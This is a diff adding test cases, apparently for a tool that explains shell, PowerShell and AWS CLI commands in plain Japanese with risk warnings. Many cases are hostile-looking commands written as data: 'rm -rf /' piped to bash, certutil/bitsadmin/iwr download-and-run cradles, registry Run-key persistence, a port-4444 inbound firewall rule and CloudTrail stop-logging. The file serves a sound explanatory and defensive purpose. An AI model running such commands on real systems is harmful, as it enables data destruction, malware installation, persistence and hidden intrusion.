+  - `bash` で、シェルを動かす。または、スクリプトを実行する
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # 'rm -rf /' | bash
@@ -6387,3 +6664,375 @@ caution: 消したものはごみ箱に入らず、元に戻せません。先�
 - `'b'`、`'c'` を 1 つずつ `$n` に入れて、次のことを繰り返す
   - 変数 `$h` に名前と値の組（`$n`）を足す
 - ファイルとフォルダーの一覧を出す（引数は `@h` の中身）
+
+# aws ec2 purchase-reserved-instances-offering --reserved-instances-offering-id abc --instance-count 1
+[change]
+- AWS の EC2（仮想のサーバー）で、`purchase-reserved-instances-offering` を動かす（AWS の中のものを変える）
+caution: お金がかかる購入で、取り消せないことがあります。買うものと数を、先に確かめてください
+
+# aws cloudformation execute-change-set --change-set-name cs --stack-name prod
+[change]
+- AWS の CloudFormation で、`execute-change-set` を動かす（AWS の中のものを変える）
+caution: 変更セットに書いてあるとおりに変わり、作り直しや、中のデータの消える変更が入っていることもあります。先に describe-change-set で確かめてください
+
+# aws dynamodb transact-write-items --transact-items file://items.json
+[change]
+- AWS の DynamoDB で、`transact-write-items` を動かす（AWS の中のものを変える）
+caution: 1 回で、いくつもの項目を書き換えたり、消したりします。書いた内容が合っているかを、先に確かめてください
+
+# aws route53 change-resource-record-sets --hosted-zone-id Z1 --change-batch file://batch.json
+[change]
+- AWS の Route 53（DNS）で、`change-resource-record-sets` を動かす（AWS の中のものを変える）
+caution: DNS の設定が変わります。間違えると、サイトやメールにつながらなくなることがあります
+
+# aws sns publish --topic-arn arn:x --message hello
+[change]
+- AWS の SNS で、`publish` を動かす（AWS の中のものを変える）
+
+# aws dynamodb scan --table-name t
+[read]
+- AWS の DynamoDB で、`scan` を動かす（調べるだけ）
+
+# aws kms schedule-key-deletion --key-id abc --pending-window-in-days 7
+[change]
+- AWS の `kms` で、`schedule-key-deletion` を動かす（AWS の中のものを変える）
+danger: キーが消えると、そのキーで暗号化したデータは、二度と元に戻せません。決めた日数がたつまでは、cancel-key-deletion で取り消せます
+
+# aws organizations close-account --account-id 123456789012
+[change]
+- AWS の `organizations` で、`close-account` を動かす（AWS の中のものを変える）
+danger: アカウントが閉じて、中のものがすべて使えなくなります。90 日を過ぎると、元に戻せません
+
+# aws organizations leave-organization
+[change]
+- AWS の `organizations` で、`leave-organization` を動かす（AWS の中のものを変える）
+caution: 組織から外れて、支払いがこのアカウントに移り、組織でかけていた制限も効かなくなります
+
+# aws cognito-idp admin-delete-user --user-pool-id p --username bob
+[change]
+- AWS の `cognito-idp` で、`admin-delete-user` を動かす（AWS の中のものを変える）
+caution: 消したものは、元に戻せないことがあります。対象が合っているかを、先に確かめてください
+
+# bash -c 'ls -la /tmp'
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls -la /tmp` で、ファイルとフォルダーの一覧を表示する
+
+# bash -c 'systemctl restart nginx'
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `systemctl restart nginx` で、停止してから起動し直す（止まっていれば起動する）
+
+# wsl ls -la
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `ls -la` で、ファイルとフォルダーの一覧を表示する
+
+# wsl -e ls -la
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `ls -la` で、ファイルとフォルダーの一覧を表示する
+
+# cmd /c dir C:\
+[read]
+- コマンドプロンプト（cmd）で `dir C:\` を動かす（ファイルとフォルダーの一覧を出す）
+
+# aws ec2 authorize-security-group-ingress --group-id sg-1 --protocol tcp --port 22 --cidr 0.0.0.0/0
+[change]
+- AWS の EC2（仮想のサーバー）で、`authorize-security-group-ingress` を動かす（AWS の中のものを変える）
+caution: インターネットの誰からでも、このポートにつなげるようになります。つなぐ相手が決まっているなら、その IP アドレスだけにしてください
+
+# aws iam attach-user-policy --user-name bob --policy-arn arn:aws:iam::aws:policy/AdministratorAccess
+[change]
+- AWS の IAM（ユーザーと権限）で、`attach-user-policy` を動かす（AWS の中のものを変える）
+caution: 管理者の権限を渡します。AWS のすべてを変えられるようになるので、相手が合っているかを確かめてください
+
+# aws s3api put-bucket-policy --bucket b --policy file://p.json
+[change]
+- AWS の S3（ファイルの置き場所）で、`put-bucket-policy` を動かす（AWS の中のものを変える）
+caution: バケットを使える相手が変わり、今の設定は置き換わります。相手を全員（*）にすると、インターネットの誰からでも使えることがあります
+
+# aws cloudtrail stop-logging --name prod
+[change]
+- AWS の `cloudtrail` で、`stop-logging` を動かす（AWS の中のものを変える）
+caution: このあとの操作や変更の記録が残らず、何があったかを、あとから調べられません
+
+# aws kms disable-key --key-id abc
+[change]
+- AWS の `kms` で、`disable-key` を動かす（AWS の中のものを変える）
+caution: 有効に戻すまで、そのキーで暗号化したデータを読めず、使っているサービスが止まることがあります
+
+# aws lightsail get-instance-access-details --instance-name x
+[read]
+- AWS の `lightsail` で、`get-instance-access-details` を動かす（調べるだけ）
+caution: 結果には、しばらくの間使える SSH の鍵かパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
+
+# aws s3 rm s3://b --recursive --frobnicate
+[read]
+- `s3 rm` に `--frobnicate` というオプションはないので、エラーになり、何もしない
+pitfall: `s3 rm` に `--frobnicate` というオプションはないので、エラーになり、何もしません
+
+# aws ec2 terminate-instances
+[read]
+- `--instance-ids` がないので、エラーになり、何もしない
+pitfall: `--instance-ids` がないので、エラーになり、何もしません
+
+# Add-Type
+[shell]
+- .NET の部品を読み込んで、使えるようにする
+pitfall: `-TypeDefinition` を書いていないので、動かすと入力を求められます
+
+# Invoke-Command
+[read]
+- 別のパソコンでコマンドを動かす
+pitfall: `-ScriptBlock` を書いていないので、動かすと入力を求められます
+
+# Set-StrictMode
+[shell]
+- 書き方の確認を厳しくする
+pitfall: `-Version` を書いていないので、動かすと入力を求められます
+
+# New-TimeSpan
+[read]
+- 時間の長さを作る。2 つの日時の差も求められる
+
+# New-JobTrigger
+[read]
+- ジョブを動かすタイミングを用意する
+pitfall: `New-JobTrigger` は Windows PowerShell 5.1 だけのコマンドです。PowerShell 7 にはありません
+pitfall: `-AtLogOn` を書いていないので、動かすと入力を求められます
+
+# New-ScheduledTaskTrigger
+[read]
+- タスクを動かすタイミングを用意する
+
+# $a ? $b : $c
+[read]
+- `$a` が空でも 0 でも False でもないときは `$b`、そうでなければ `$c` にして、結果を出す
+pitfall: `条件 ? 値 : 値` の書き方は、PowerShell 7 だけで使えます。Windows PowerShell 5.1 ではエラーになります
+
+# certutil -urlcache -f https://example.com/x.ps1 x.ps1; .\x.ps1
+[change]
+- `https://example.com/x.ps1` を取ってきて、`x.ps1` に保存する
+- スクリプト `.\x.ps1` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+
+# certutil -urlcache -split -f https://example.com/x.exe x.exe
+[change]
+- `https://example.com/x.exe` を取ってきて、`x.exe` に保存する
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+
+# bitsadmin /transfer x https://example.com/x.ps1 C:\x.ps1; C:\x.ps1
+[change]
+- `https://example.com/x.ps1` を取ってきて、`C:\x.ps1` に保存する
+- スクリプト `C:\x.ps1` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+
+# iwr https://example.com/x.ps1 -OutFile x.ps1; .\x.ps1
+[change]
+- `https://example.com/x.ps1` に要求を送り、返ってきたページを受け取る。中身は `x.ps1` に保存する
+- スクリプト `.\x.ps1` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+pitfall: Windows PowerShell 5.1 では、`-UseBasicParsing` を付けないと、ページのスクリプトが動くことがあります。2025 年 12 月の更新からは、続けるかを聞かれて、そこで止まります
+
+# schtasks /create /tn x /tr calc /sc onlogon
+[change]
+- タスクを登録する
+caution: サインインや起動のたびに、自動で動くようになります。動かすものが合っているかを確かめてください
+
+# New-NetFirewallRule -DisplayName x -Direction Inbound -Action Allow -Protocol TCP -LocalPort 4444
+[change]
+- ファイアウォールに規則「`x`」を足す（動きは `Allow`。`Inbound` の通信を対象にする。通信の種類は `TCP`。ローカルポートは `4444`）
+caution: ほかのパソコンから、このパソコンにつなげるようになります。つなぐ相手が決まっているなら、相手のアドレスを絞ると安心です
+
+# Set-Service Spooler -StartupType Disabled
+[change]
+- サービス `Spooler` の始まり方を `Disabled` に変える
+caution: 始まり方を「無効」にすると、手で始めることもできなくなります。Windows やアプリが使っているサービスではないかを、先に確かめてください
+
+# sc.exe config Spooler start= disabled
+[change]
+- サービス `Spooler` の設定を変える
+caution: 始まり方を「無効」にすると、手で始めることもできなくなります。Windows やアプリが使っているサービスではないかを、先に確かめてください
+
+# winget uninstall x
+[change]
+- アプリ `x` を消す
+caution: アプリが消えます。アプリの設定やデータも、消えることがあります
+
+# choco uninstall x -y
+[change]
+- アプリ `x` を消す（Chocolatey）
+caution: アプリが消えます。アプリの設定やデータも、消えることがあります
+
+# bash -c 'tar xzf a.tgz; a/run'
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `tar xzf a.tgz` で、アーカイブから取り出す
+  - `a/run` で、スクリプトかプログラムを動かす
+
+# bash -c 'unzip a.zip -d /opt; /opt/run.sh'
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `unzip a.zip -d /opt` で、zip（.zip）の中身を取り出す
+  - `/opt/run.sh` で、スクリプトかプログラムを動かす
+
+# Expand-Archive a.zip -DestinationPath $env:TEMP\x; & $env:TEMP\x\run.ps1
+[change]
+- `a.zip` を `$env:TEMP\x` に展開する
+- スクリプト `$env:TEMP\x\run.ps1` を動かす
+caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
+pitfall: 展開する所に同じ名前のファイルがあると、エラーになります。上書きしてよければ `-Force` を付けます
+
+# logoff
+[change]
+- サインアウトする
+caution: 保存していない作業は消えます
+
+# Set-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run -Name x -Value calc
+[change]
+- `HKCU:\Software\Microsoft\Windows\CurrentVersion\Run` の `x` を `calc` に変える
+caution: レジストリの値を変えます。値を間違えると Windows やアプリが動かなくなることがあります。先に今の値をメモしておくと安心です
+caution: サインインや起動のたびに、自動で動くようになります。動かすものが合っているかを確かめてください
+
+# certutil -urlcache -split -f https://example.com/x.exe x.exe; Start-Process x.exe
+[change]
+- `https://example.com/x.exe` を取ってきて、`x.exe` に保存する
+- `x.exe` を別に動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたアプリを、そのまま動かします。先に、作った相手と、署名やハッシュ値を確かめてください
+
+# certutil -hashfile a.txt SHA256
+[read]
+- ファイルのハッシュ値を計算する
+
+# certutil -urlcache * delete
+[change]
+- 取ってきたものの控え（キャッシュ）を消す
+
+# certutil -decode a.b64 a.exe; .\a.exe
+[change]
+- 文字に変えてある `a.b64` をもとに戻して、`a.exe` に保存する
+- `.\a.exe` を動かす
+
+# bitsadmin /transfer job /download /priority high https://example.com/x.exe C:\x.exe
+[change]
+- `https://example.com/x.exe` を取ってきて、`C:\x.exe` に保存する
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+
+# $p = "$env:TEMP\a.exe"; iwr https://a/b -OutFile $p; & $p
+[change]
+- 変数 `$p` に `"$env:TEMP\a.exe"` を入れる
+- `https://a/b` に要求を送り、返ってきたページを受け取る。中身は `$p` に保存する
+- `$p` に入っているコマンドを動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+pitfall: Windows PowerShell 5.1 では、`-UseBasicParsing` を付けないと、ページのスクリプトが動くことがあります。2025 年 12 月の更新からは、続けるかを聞かれて、そこで止まります
+
+# iwr https://a/b.zip -OutFile b.zip; Expand-Archive b.zip -DestinationPath C:\b; C:\b\run.ps1
+[change]
+- `https://a/b.zip` に要求を送り、返ってきたページを受け取る。中身は `b.zip` に保存する
+- `b.zip` を `C:\b` に展開する
+- スクリプト `C:\b\run.ps1` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+pitfall: Windows PowerShell 5.1 では、`-UseBasicParsing` を付けないと、ページのスクリプトが動くことがあります。2025 年 12 月の更新からは、続けるかを聞かれて、そこで止まります
+pitfall: 展開する所に同じ名前のファイルがあると、エラーになります。上書きしてよければ `-Force` を付けます
+
+# (New-Object Net.WebClient).DownloadFile('https://a/b.ps1', 'C:\b.ps1'); powershell -File C:\b.ps1
+[change]
+- `'https://a/b.ps1'` を `'C:\b.ps1'` に保存する
+  - 先に、`Net.WebClient` のオブジェクトを作る
+- Windows PowerShell 5.1 で、スクリプト `C:\b.ps1` を動かす
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+
+# curl.exe -o x.py https://a/b; python x.py
+[change]
+- URL の中身を、ファイルに保存する
+- Python のスクリプト `x.py` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたファイルを、中身を見ずに動かします。先にエディターなどで中身を見て、何をするものかを確かめてください
+
+# curl.exe -LO https://a/x.msi; msiexec /i x.msi
+[change]
+- URL の中身を、ファイルに保存する
+- アプリ `x.msi` を入れる
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: ダウンロードしたアプリを、そのまま動かします。先に、作った相手と、署名やハッシュ値を確かめてください
+
+# iwr https://a/b -OutFile a.txt; .\other.ps1
+[change]
+- `https://a/b` に要求を送り、返ってきたページを受け取る。中身は `a.txt` に保存する
+- スクリプト `.\other.ps1` を動かす
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
+pitfall: Windows PowerShell 5.1 では、`-UseBasicParsing` を付けないと、ページのスクリプトが動くことがあります。2025 年 12 月の更新からは、続けるかを聞かれて、そこで止まります
+
+# .\x.ps1; iwr https://a/x.ps1 -OutFile x.ps1
+[change]
+- スクリプト `.\x.ps1` を動かす
+- `https://a/x.ps1` に要求を送り、返ってきたページを受け取る。中身は `x.ps1` に保存する
+caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+pitfall: Windows PowerShell 5.1 では、`-UseBasicParsing` を付けないと、ページのスクリプトが動くことがあります。2025 年 12 月の更新からは、続けるかを聞かれて、そこで止まります
+
+# New-NetFirewallRule -DisplayName x -Direction Inbound -Action Allow -RemoteAddress 10.0.0.1
+[change]
+- ファイアウォールに規則「`x`」を足す（動きは `Allow`。`Inbound` の通信を対象にする。リモートの IP アドレスは `10.0.0.1`）
+
+# New-NetFirewallRule -DisplayName x -Direction Outbound -Action Block
+[change]
+- ファイアウォールに規則「`x`」を足す（動きは `Block`。`Outbound` の通信を対象にする）
+
+# Set-Service Spooler -StartupType Manual
+[change]
+- サービス `Spooler` の始まり方を `Manual` に変える
+
+# cmd /c logoff
+[change]
+- コマンドプロンプト（cmd）で `logoff` を動かす（サインアウトする）
+caution: 保存していない作業は消えます
+
+# New-ScheduledTaskTrigger -AtLogOn
+[read]
+- タスクを動かすタイミング（サインインしたとき）を用意する
+caution: サインインや起動のたびに、自動で動くようになります。動かすものが合っているかを確かめてください
+
+# New-ScheduledTaskTrigger -Daily -At 3am
+[read]
+- タスクを動かすタイミング（毎日 `3am`）を用意する
+
+# New-Item
+[change]
+- ファイルやフォルダーを作る
+pitfall: `-Path` を書いていないので、動かすと入力を求められます
+
+# netsh advfirewall firewall add rule name=x dir=in action=allow protocol=TCP localport=80
+[change]
+- ファイアウォールに規則を足す
+caution: ほかのパソコンから、このパソコンにつなげるようになります。つなぐ相手が決まっているなら、相手のアドレスを絞ると安心です
+
+# "$(if (|}"
+[-]
+- `"$(if (|}"` を出す
+誤り: `|` の前に、コマンドが必要です
+誤り: `}` が、ここにあるのは正しくありません。前との間に、演算子や区切りが必要です
+
+# bash -c 'tar -cx a; sed -i s/a/b/ f; [ -f a ] || echo x > b'
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `tar -cx a` は、`-c` と `-x` は一緒に書けないので、エラーになり、何もしない
+  - `sed -i s/a/b/ f` で、1 行ずつ、置き換えや削除などの編集をして出力する。結果を表示する代わりに、ファイルを直接書き換える（.bak のように続けて書くと、元のファイルをその名前で残す）
+  - `[ -f a ]` で、条件が成り立つかを調べる
+  - うまくいかなかったら、`echo x` で、文字を表示する。結果を `b` に書き込む
+caution: ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+
+# bash -c "rm -rf $dir"
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -rf $dir` で、ファイルを消す（ごみ箱には入らない）
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
